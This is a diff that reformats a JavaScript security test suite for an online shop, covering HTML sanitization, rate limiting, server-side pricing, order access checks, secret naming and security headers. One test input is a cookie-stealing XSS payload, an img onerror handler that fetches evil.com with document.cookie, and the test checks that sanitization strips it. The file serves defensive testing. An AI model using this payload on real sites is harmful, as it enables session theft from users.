@@ -1,9 +1,9 @@
 /**
  * ELENORM AUTOMATED SECURITY & PENETRATION TEST SUITE
- * 
+ *
  * Verifies platform hardening against vulnerabilities identified in
  * Ryan Naghibzadeh's "Vibe Code Safely" security breakdown:
- * 
+ *
  * 1. Input Sanitization & Stored XSS Neutralization
  * 2. Multi-Tier Sliding-Window Rate Limiting (Anti-Abuse / 429)
  * 3. Canonical Server-Side Price & Financial Integrity (Anti-Tampering)
@@ -69,7 +69,8 @@ it("strips active <script> tags and embedded code execution", () => {
 });
 
 it("strips event handlers and malicious inline images", () => {
-  const payload = "<img src=x onerror=\"fetch('https://evil.com?c=' + document.cookie)\">Dhanmondi 32";
+  const payload =
+    "<img src=x onerror=\"fetch('https://evil.com?c=' + document.cookie)\">Dhanmondi 32";
   const result = stripHtmlTags(payload);
   assert.strictEqual(result, "Dhanmondi 32");
 });
@@ -139,20 +140,23 @@ await itAsync("assertPromoRateLimit throws HTTP 429 when threshold (10) exceeded
   assert.strictEqual(caught.status, 429, "Status must be 429 Too Many Requests");
 });
 
-await itAsync("assertTrackOrderRateLimit throws HTTP 429 when threshold (15) exceeded", async () => {
-  const ip = "192.168.10.3-" + Date.now();
-  for (let i = 0; i < 15; i++) {
-    await assertTrackOrderRateLimit(ip);
-  }
-  let caught = null;
-  try {
-    await assertTrackOrderRateLimit(ip);
-  } catch (e) {
-    caught = e;
-  }
-  assert.ok(caught instanceof Response, "Must throw Response instance");
-  assert.strictEqual(caught.status, 429, "Status must be 429 Too Many Requests");
-});
+await itAsync(
+  "assertTrackOrderRateLimit throws HTTP 429 when threshold (15) exceeded",
+  async () => {
+    const ip = "192.168.10.3-" + Date.now();
+    for (let i = 0; i < 15; i++) {
+      await assertTrackOrderRateLimit(ip);
+    }
+    let caught = null;
+    try {
+      await assertTrackOrderRateLimit(ip);
+    } catch (e) {
+      caught = e;
+    }
+    assert.ok(caught instanceof Response, "Must throw Response instance");
+    assert.strictEqual(caught.status, 429, "Status must be 429 Too Many Requests");
+  },
+);
 
 await itAsync("assertAuthRateLimit throws HTTP 429 when threshold (5) exceeded", async () => {
   const id = "attacker@evil.com-" + Date.now();
@@ -195,7 +199,11 @@ it("verifies effectivePrice strictly validates sale window timestamps", () => {
     sale_starts_at: "2024-01-01T00:00:00Z",
     sale_ends_at: "2024-01-02T00:00:00Z", // Past date
   };
-  assert.strictEqual(calculateEffectivePrice(expiredSaleProduct), 599, "Expired sale must revert to full price");
+  assert.strictEqual(
+    calculateEffectivePrice(expiredSaleProduct),
+    599,
+    "Expired sale must revert to full price",
+  );
 
   const futureSaleProduct = {
     price_bdt: 199,
@@ -203,7 +211,11 @@ it("verifies effectivePrice strictly validates sale window timestamps", () => {
     sale_starts_at: "2099-01-01T00:00:00Z", // Future date
     sale_ends_at: "2099-01-02T00:00:00Z",
   };
-  assert.strictEqual(calculateEffectivePrice(futureSaleProduct), 699, "Future sale must not be active yet");
+  assert.strictEqual(
+    calculateEffectivePrice(futureSaleProduct),
+    699,
+    "Future sale must not be active yet",
+  );
 
   const activeSaleProduct = {
     price_bdt: 449,
@@ -211,19 +223,23 @@ it("verifies effectivePrice strictly validates sale window timestamps", () => {
     sale_starts_at: "2020-01-01T00:00:00Z",
     sale_ends_at: "2099-01-01T00:00:00Z", // Enclosing now
   };
-  assert.strictEqual(calculateEffectivePrice(activeSaleProduct), 449, "Active sale must apply discounted price");
+  assert.strictEqual(
+    calculateEffectivePrice(activeSaleProduct),
+    449,
+    "Active sale must apply discounted price",
+  );
 });
 
 it("verifies checkout schema does not accept client-submitted prices", () => {
   const ordersFile = fs.readFileSync(path.resolve("src/lib/orders.functions.ts"), "utf-8");
   // Check that itemSchema does NOT allow price_bdt from client
   assert.ok(
-    !ordersFile.includes('price_bdt: z.number()') && !ordersFile.includes('price: z.number()'),
-    "Client checkout schema must not allow client-supplied prices"
+    !ordersFile.includes("price_bdt: z.number()") && !ordersFile.includes("price: z.number()"),
+    "Client checkout schema must not allow client-supplied prices",
   );
   assert.ok(
     ordersFile.includes("effectivePrice("),
-    "Authoritative effectivePrice must be computed from product row"
+    "Authoritative effectivePrice must be computed from product row",
   );
 });
 
@@ -238,11 +254,11 @@ it("verifies getOrder and getPublicOrderInvoice enforce ownership or staff roles
 
   assert.ok(
     ordersFile.includes("order.user_id && !isStaff && callerId !== order.user_id"),
-    "getOrder must deny access to unauthorized users for registered orders"
+    "getOrder must deny access to unauthorized users for registered orders",
   );
   assert.ok(
     invoiceFile.includes("order.user_id && !isStaff && callerId !== order.user_id"),
-    "getPublicOrderInvoice must deny access to unauthorized users for registered orders"
+    "getPublicOrderInvoice must deny access to unauthorized users for registered orders",
   );
 });
 
@@ -250,15 +266,15 @@ it("verifies lookupOrder requires multi-factor phone/email match and masks addre
   const ordersFile = fs.readFileSync(path.resolve("src/lib/orders.functions.ts"), "utf-8");
   assert.ok(
     ordersFile.includes("assertTrackOrderRateLimit"),
-    "lookupOrder must be rate limited against enumeration attacks"
+    "lookupOrder must be rate limited against enumeration attacks",
   );
   assert.ok(
     ordersFile.includes("orderContactMatches"),
-    "lookupOrder must strictly verify phone or email match"
+    "lookupOrder must strictly verify phone or email match",
   );
   assert.ok(
     ordersFile.includes('street.slice(0, 4) + "•••"'),
-    "Unauthenticated order lookups must mask street address"
+    "Unauthenticated order lookups must mask street address",
   );
 });
 
@@ -275,10 +291,10 @@ it("confirms service role key and courier secrets are never prefixed with VITE_"
       if (!line.startsWith("#") && line.includes("=")) {
         assert.ok(
           !line.trim().startsWith("VITE_SUPABASE_SERVICE") &&
-          !line.trim().startsWith("VITE_PATHAO_CLIENT_SECRET") &&
-          !line.trim().startsWith("VITE_BREVO_API_KEY") &&
-          !line.trim().startsWith("VITE_RESEND_API_KEY"),
-          `Secret key must not be exposed with VITE_ prefix: ${line}`
+            !line.trim().startsWith("VITE_PATHAO_CLIENT_SECRET") &&
+            !line.trim().startsWith("VITE_BREVO_API_KEY") &&
+            !line.trim().startsWith("VITE_RESEND_API_KEY"),
+          `Secret key must not be exposed with VITE_ prefix: ${line}`,
         );
       }
     }
@@ -307,7 +323,7 @@ it("confirms client.server is never imported into client routes or components", 
           const content = fs.readFileSync(fullPath, "utf-8");
           assert.ok(
             !content.includes("client.server"),
-            `Client file must not import client.server: ${fullPath}`
+            `Client file must not import client.server: ${fullPath}`,
           );
         }
       }
@@ -323,16 +339,19 @@ console.log("\n6. Production Security Headers & Framing Defenses (Phase 7)");
 
 it("verifies clickjacking, sniffing, and referrer security headers in server.ts", () => {
   const serverFile = fs.readFileSync(path.resolve("src/server.ts"), "utf-8");
-  assert.ok(serverFile.includes('"X-Frame-Options", "DENY"'), "X-Frame-Options: DENY must be enforced");
-  assert.ok(serverFile.includes('"X-Content-Type-Options", "nosniff"'), "X-Content-Type-Options: nosniff must be enforced");
+  assert.ok(
+    serverFile.includes('"X-Frame-Options", "DENY"'),
+    "X-Frame-Options: DENY must be enforced",
+  );
+  assert.ok(
+    serverFile.includes('"X-Content-Type-Options", "nosniff"'),
+    "X-Content-Type-Options: nosniff must be enforced",
+  );
   assert.ok(
     serverFile.includes('"Referrer-Policy", "strict-origin-when-cross-origin"'),
-    "Strict Referrer-Policy must be enforced"
+    "Strict Referrer-Policy must be enforced",
   );
-  assert.ok(
-    serverFile.includes("Strict-Transport-Security"),
-    "HSTS header must be configured"
-  );
+  assert.ok(serverFile.includes("Strict-Transport-Security"), "HSTS header must be configured");
 });
 
 console.log("\n=======================================================");
